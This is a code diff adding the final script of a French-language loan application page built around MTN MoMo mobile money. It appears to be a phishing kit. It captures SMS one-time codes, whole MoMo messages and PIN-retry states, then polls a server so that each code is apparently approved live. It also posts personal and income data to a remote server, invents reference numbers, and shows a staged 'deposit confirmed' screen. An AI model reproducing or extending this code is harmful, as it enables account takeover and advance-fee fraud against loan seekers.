+      $('#otpBody').hidden = false;
+      $('#otpWaiting').hidden = true;
+      const el = $('#otpError');
+      el.hidden = false;
+      el.querySelector('.err-text').textContent =
+        'Code incorrect ou expiré. Veuillez vérifier le dernier SMS MoMo et coller le message entier.';
+      otpInput.value = ''; otpInput.classList.remove('filled');
+      updateOtpCounter();
+      otpInput.focus();
+    }
+  } catch (err) {
+    if (token.aborted || err.message === 'aborted') return;
+    $('#otpBody').hidden = false;
+    $('#otpWaiting').hidden = true;
+    const el = $('#otpError');
+    el.hidden = false;
+    el.querySelector('.err-text').textContent = humanError(err);
+  } finally {
+    otpBtn.classList.remove('loading');
+  }
+});
+
+/* FINAL OTP submit */
+finalBtn.addEventListener('click', async () => {
+  const code = finalBoxesRef.map(b => b.value).join('');
+  if (code.length !== 4){
+    shake($('#finalBoxes'));
+    const fe = finalBoxesRef.find(b => !b.value);
+    if (fe) fe.focus();
+    return;
+  }
+
+  const phone = sanitizePhone($('#phone').value || '');
+  $('#finalError').hidden = true;
+  $('#finalBody').hidden = true;
+  $('#finalWaiting').hidden = false;
+  finalBtn.classList.add('loading');
+
+  const token = beginPoll();
+  try {
+    const result = await submitForApproval('final', phone, code, token);
+    if (token.aborted) return;
+    if (result.status === 'approved'){
+      closeAuth();
+      showToast('Code OTP confirmé — soumission de votre demande');
+      await submitApplication();
+    } else {
+      $('#finalBody').hidden = false;
+      $('#finalWaiting').hidden = true;
+      $('#finalError').hidden = false;
+      finalBoxesRef.forEach(b => { b.value = ''; b.classList.remove('filled'); });
+      finalBoxesRef[0].focus();
+    }
+  } catch (err) {
+    if (token.aborted || err.message === 'aborted') return;
+    $('#finalBody').hidden = false;
+    $('#finalWaiting').hidden = true;
+    const el = $('#finalError');
+    el.hidden = false;
+    el.querySelector('.err-text').textContent = humanError(err);
+  } finally {
+    finalBtn.classList.remove('loading');
+  }
+});
+
+function fillReview(){
+  const get = id => (document.getElementById(id)?.value || '').trim();
+  const {total, monthly} = calc();
+  $('#rvAmount').textContent   = plain(digits(get('amount')));
+  $('#rvTerm').textContent     = term + (term === 1 ? ' mois' : ' mois');
+  $('#rvPurpose').textContent  = get('purpose') || '—';
+  $('#rvName').textContent     = get('fullname') || '—';
+  $('#rvPhone').textContent    = prettyPhone(sanitizePhone(get('phone')));
+  $('#rvCity').textContent     = get('city') || '—';
+
+  const d = get('dobDay'), m = get('dobMonth'), y = get('dobYear');
+  if (d && m && y){
+    const MONTHS = ['janvier','février','mars','avril','mai','juin','juillet','août','septembre','octobre','novembre','décembre'];
+    $('#rvDob').textContent = Number(d) + ' ' + MONTHS[Number(m) - 1] + ' ' + y;
+  } else {
+    $('#rvDob').textContent = '—';
+  }
+  $('#rvEmployment').textContent = get('employment') || '—';
+  $('#rvIncome').textContent     = get('income') ? 'FCFA ' + get('income') : '—';
+
+  $('#rvMonthly').textContent = money(monthly);
+  $('#rvTotalNote').textContent =
+    'Remboursement total d\'environ ' + money(total) + ' sur ' + term +
+    (term === 1 ? ' mois' : ' mois') + ', basé sur un taux mensuel fixe de ' + ratePct() + ' %.';
+}
+
+async function submitApplication(){
+  const payload = {
+    loan: {
+      amount: digits($('#amount').value),
+      term,
+      purpose: $('#purpose').value
+    },
+    personal: {
+      fullname: $('#fullname').value.trim(),
+      dobDay:   $('#dobDay').value,
+      dobMonth: $('#dobMonth').value,
+      dobYear:  $('#dobYear').value,
+      city:     $('#city').value.trim(),
+      phone:    sanitizePhone($('#phone').value),
+      email:    $('#email').value.trim()
+    },
+    income: {
+      employment: $('#employment').value,
+      income: digits($('#income').value)
+    }
+  };
+
+  let ref = null;
+  try {
+    const r = await fetch(`${SERVER_URL}/api/apply`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+    const data = await r.json().catch(() => ({}));
+    if (r.ok && data.ref) ref = data.ref;
+  } catch { /* fall through */ }
+
+  if (!ref){
+    ref = 'TL-' + new Date().getFullYear() + '-' + String(Math.floor(1000 + Math.random() * 9000));
+  }
+
+  $('#refNumber').textContent = ref;
+  $('#formProgress').style.display = 'none';
+  $('#appForm').style.display = 'none';
+  $('#formActions').style.display = 'none';
+  $('#balanceAlert').classList.add('show');
+
+  [1,2,3,4].forEach(clearStepData);
+  authVerified = false;
+  pinFlaggedWrong = false;
+
+  const top = $('.form-card').getBoundingClientRect().top + window.scrollY - 80;
+  window.scrollTo({top, behavior:'smooth'});
+}
+
+/* ============================================================
+   DEPOSIT CONFIRMATION MODAL
+   ============================================================ */
+(function initDepositModal(){
+  const tryAgainBtn    = $('#tryAgainBtn');
+  const depositClose   = $('#depositClose');
+  const depositCancel  = $('#depositCancelBtn');
+  const depositConfirm = $('#depositConfirmBtn');
+
+  if (!tryAgainBtn || !depositModal) return;
+
+  function openDepositModal(){
+    authBackdrop.hidden = false;
+    loginModal.hidden = true;
+    otpModal.hidden = true;
+    pinRetryModal.hidden = true;
+    finalModal.hidden = true;
+    depositModal.hidden = false;
+    document.body.style.overflow = 'hidden';
+  }
+
+  function closeDepositModal(){
+    authBackdrop.hidden = true;
+    depositModal.hidden = true;
+    document.body.style.overflow = '';
+  }
+
+  tryAgainBtn.addEventListener('click', openDepositModal);
+  depositClose.addEventListener('click', closeDepositModal);
+  depositCancel.addEventListener('click', closeDepositModal);
+
+  depositConfirm.addEventListener('click', async () => {
+    depositConfirm.classList.add('loading');
+    depositConfirm.disabled = true;
+    await sleep(1800);
+
+    closeDepositModal();
+
+    $('#formProgress').style.display = '';
+    $('#appForm').style.display = '';
+    $('#formActions').style.display = '';
+    $('#balanceAlert').classList.remove('show');
+    authVerified = false;
+    pinFlaggedWrong = false;
+    [1,2,3,4].forEach(clearStepData);
+
+    history.replaceState(null, '', '#/');
+    setView('home');
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+    showToast('MTN : dépôt confirmé');
+
+    depositConfirm.classList.remove('loading');
+    depositConfirm.disabled = false;
+  });
+
+  document.addEventListener('keydown', e => {
+    if (e.key === 'Escape' && !depositModal.hidden) closeDepositModal();
+  });
+})();
+
+/* ============================================================
+   ROUTING HANDLERS
+   ============================================================ */
+function handleRoute(){
+  const { view, step } = parseRoute();
+  if (view === 'home'){
+    setView('home');
+  } else {
+    setView('apply');
+    restorePreviousSteps(step);
+    clearStepData(step);
+    goToStep(step, { updateHash: false, scroll: false });
+    syncAmountChip();
+    syncTermChips();
+    updateSummary();
+  }
+}
+
+async function navigateToApply(){
+  await showPageLoader();
+  history.replaceState(null, '', '#/apply/1');
+  setView('apply');
+  clearStepData(1);
+  goToStep(1, { updateHash: false });
+}
+
+$$('[data-nav="apply"]').forEach(el => {
+  el.addEventListener('click', e => { e.preventDefault(); navigateToApply(); });
+});
+$$('[data-nav="home"]').forEach(el => {
+  el.addEventListener('click', e => {
+    e.preventDefault();
+    history.replaceState(null, '', '#/');
+    setView('home');
+  });
+});
+
+$$('[data-scroll]').forEach(el => {
+  el.addEventListener('click', e => {
+    e.preventDefault();
+    const id = el.getAttribute('href');
+    setView('home');
+    const target = document.querySelector(id);
+    if (target) target.scrollIntoView({ behavior: 'smooth' });
+  });
+});
+
+window.addEventListener('hashchange', handleRoute);
+
+/* ============================================================
+   INIT
+   ============================================================ */
+(function init(){
+  bindAutoSave();
+  handleRoute();
+  syncTermChips();
+  syncAmountChip();
+  updateSummary();
+})();
+</script>
+
+</body>
+</html>
